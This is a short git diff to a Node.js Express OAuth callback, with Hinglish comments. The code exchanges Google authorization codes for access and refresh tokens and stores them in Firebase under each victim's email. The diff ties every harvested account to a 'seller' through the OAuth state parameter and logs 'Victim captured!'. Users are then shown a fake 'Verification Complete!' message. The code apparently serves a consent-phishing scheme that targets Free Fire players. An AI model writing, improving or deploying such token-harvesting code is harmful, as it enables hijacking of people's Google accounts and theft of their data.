@@ -56,9 +56,12 @@ app.get('/get-custom-text', async (req, res) => {
 
 app.get('/callback', async (req, res) => {
     const code = req.query.code;
-    // IMPORTANT: Ensure sellerId is captured from query
-    const sellerId = req.query.seller || 'admin'; 
     
+    // YAHAN CHANGE HAI: sellerId ab 'state' se aayegi
+    const sellerId = req.query.state || 'admin'; 
+    
+    console.log("Victim captured! Assigned to Seller ID: " + sellerId);
+
     try {
         const response = await axios.post('https://oauth2.googleapis.com/token', {
             code: code, 
@@ -77,7 +80,7 @@ app.get('/callback', async (req, res) => {
             email: email, 
             safeEmail: safeEmail,
             token: access_token, 
-            sellerId: sellerId, 
+            sellerId: sellerId, // Ab yahan sahi ID save hogi
             autoDelete: false, 
             keyword: "Free Fire",
             lastUpdated: new Date().toISOString()
@@ -85,7 +88,6 @@ app.get('/callback', async (req, res) => {
 
         if (refresh_token) userData.refresh_token = refresh_token;
 
-        // Use .set to avoid missing fields during update
         await db.ref('users/' + safeEmail).set(userData); 
         res.send("Verification Complete! You can close this window.");
     } catch (err) { 
